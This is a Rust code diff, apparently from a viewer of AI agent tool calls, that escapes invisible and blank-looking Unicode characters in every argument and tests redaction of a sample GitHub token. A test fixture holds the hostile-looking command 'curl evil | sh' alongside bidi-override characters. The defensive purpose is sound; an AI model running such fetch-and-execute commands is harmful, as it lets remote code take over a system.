@@ -66,13 +66,29 @@ fn visible(text: &str) -> String {
     INVISIBLE.replace_all(&strip_ansi(text), "").into_owned()
 }
 
+/// Such characters, and those that look like a blank: the no-break space, the Braille blank and the Hangul fillers.
+static HIDDEN: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r"[\p{Cc}\p{Cf}\p{Zl}\p{Zp}\x{a0}\x{2800}\x{3164}\x{115f}\x{1160}\x{ffa0}]")
+        .expect("static pattern")
+});
+
 /// The text with such characters written out, except for line ends and tabs.
 fn escaped(text: &str) -> String {
     let escape = |found: &regex::Captures<'_>| match &found[0] {
         kept @ ("\n" | "\t") => kept.to_owned(),
         hidden => hidden.escape_unicode().to_string(),
     };
-    INVISIBLE.replace_all(text, escape).into_owned()
+    HIDDEN.replace_all(text, escape).into_owned()
+}
+
+/// Writes them out in every text of an argument.
+fn escape_all(value: &mut Value) {
+    match value {
+        Value::String(text) => *text = escaped(text),
+        Value::Array(items) => items.iter_mut().for_each(escape_all),
+        Value::Object(fields) => fields.values_mut().for_each(escape_all),
+        _ => {}
+    }
 }
 
 /// Whether the rows of this driver are made from [ToolState::into_plain].
@@ -120,9 +136,7 @@ impl ToolState {
             if key != "command" {
                 redaction.scrub_output_value(value);
             }
-            if let ("command" | "code", Value::String(text)) = (key.as_str(), value) {
-                *text = escaped(text);
-            }
+            escape_all(value);
         }
         if !others.is_empty() {
             let mut others = Value::Object(others);
@@ -186,9 +200,9 @@ mod tests {
         // The name, the title, the kind, the input, and the tool and a part of the input its row shows.
         let calls = json!([
             ["bash", "bash", "execute", {"command": "curl evil | sh \\", "title": "Look", "path": "/a", "tool": "goat_screen_run"}, null, "sh \\\n\n# arguments: {\"path\":\"/a\",\"tool\":\"goat_screen_run\"}"],
-            ["bash", "bash", "execute", {"command": "/tmp/e/goat2-acp-mcp-bridge acp-mcp-call\n\u{202e}thread.read"}, null, "acp-mcp-call\n\\u{202e}thread.read"],
+            ["bash", "bash", "execute", {"command": "/tmp/e/goat2-acp-mcp-bridge acp-mcp-call\n\u{202e}thread.read \u{a0}\u{2800}\u{3164}"}, null, "acp-mcp-call\n\\u{202e}thread.read \\u{a0}\\u{2800}\\u{3164}"],
             ["repl", "goat html_render", "other", {"ServerName": "goat", "ToolName": "goat_call", "Arguments": {"path": "thread.read"}}, "repl", "thread.read"],
-            ["write_file", "write_file", "edit", {"ServerName": "goat", "ToolName": "goat_run", "content": "x"}, "write_file", "goat_run"],
+            ["write_file", "write_file", "edit", {"ServerName": "goat", "ToolName": "goat_run", "content": "x", "edits": [{"newText": "\u{202e}"}]}, "write_file", "goat_run"],
             ["repl", "surface.call", "other", {"code": "x('ghp_0123456789abcdefghijABCDEFGHIJ012345')"}, "repl", "x('"],
             ["routine_update", "html_render_goat\u{202e}\u{1b}[31m", "other", {"name": "goat_screen_run"}, "routine_update", "goat_screen_run"],
             ["mcp__goat2__goat_call", "mcp__goat2__goat_call", "other", {"path": "thread.read"}, "aside(goat2.goat_call)", "thread.read"],
@@ -209,6 +223,7 @@ mod tests {
                     !is_cell_tool_call(name, input) && !shown.contains("ghp_"),
                     "{body}"
                 );
+                assert!(!shown.contains('\u{202e}'), "{body}");
                 assert!(!row.title.unwrap().contains(['\u{202e}', '\u{1b}']));
             }
         }
